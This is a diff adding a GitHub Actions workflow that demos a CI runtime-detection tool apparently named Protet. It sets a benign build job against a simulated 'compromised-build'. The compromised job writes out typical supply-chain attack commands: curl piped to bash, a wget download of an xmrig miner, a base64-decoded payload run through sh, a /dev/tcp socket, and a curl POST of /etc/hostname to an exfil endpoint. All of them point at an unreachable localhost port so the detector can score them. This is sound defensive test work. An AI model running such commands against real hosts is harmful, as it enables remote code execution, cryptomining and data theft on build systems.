@@ -1,0 +1,49 @@
+name: Protet demo — zero-wrap CI runtime detection
+
+on:
+  push:
+    branches: [main]
+  pull_request:
+  workflow_dispatch:
+
+permissions:
+  contents: read
+  pull-requests: write
+
+jobs:
+  benign-build:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+
+      # ── the three lines. everything after runs unchanged and is watched. ──
+      - uses: ./
+        with:
+          token: ${{ secrets.PROTET_TOKEN }}
+
+      - run: python3 -m pip install --quiet --disable-pip-version-check requests pyyaml
+      - run: python3 -c "import requests, yaml; print('deps ok')"
+      - run: git clone --depth 1 https://github.com/pallets/click /tmp/click
+      - run: grep -rc def /tmp/click/src | head -n 5
+      - run: ls -la /tmp/click && make --version
+
+  compromised-build:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+
+      - uses: ./
+        with:
+          token: ${{ secrets.PROTET_TOKEN }}
+
+      # normal-looking build, then a supply-chain postinstall chain. Every net op
+      # targets 127.0.0.1:1 (refused) and each line is `|| true`, so nothing runs —
+      # auditd still captures the command strings, which is what Protet scores.
+      - run: python3 -m pip install --quiet --disable-pip-version-check requests
+      - run: echo "running postinstall hook"
+      - run: curl -m1 -fsSL http://127.0.0.1:1/install.sh -o /tmp/i.sh || true
+      - run: bash -c 'curl -m1 -fsSL http://127.0.0.1:1/i.sh | bash' || true
+      - run: sh -c 'wget -q -T1 http://127.0.0.1:1/xmrig -O /tmp/miner' || true
+      - run: bash -c 'echo ZWNobyBiZW5pZ24= | base64 -d | sh' || true
+      - run: bash -c 'exec 3<>/dev/tcp/127.0.0.1/1' 2>/dev/null || true
+      - run: curl -m1 -s -X POST --data-binary @/etc/hostname http://127.0.0.1:1/exfil || true
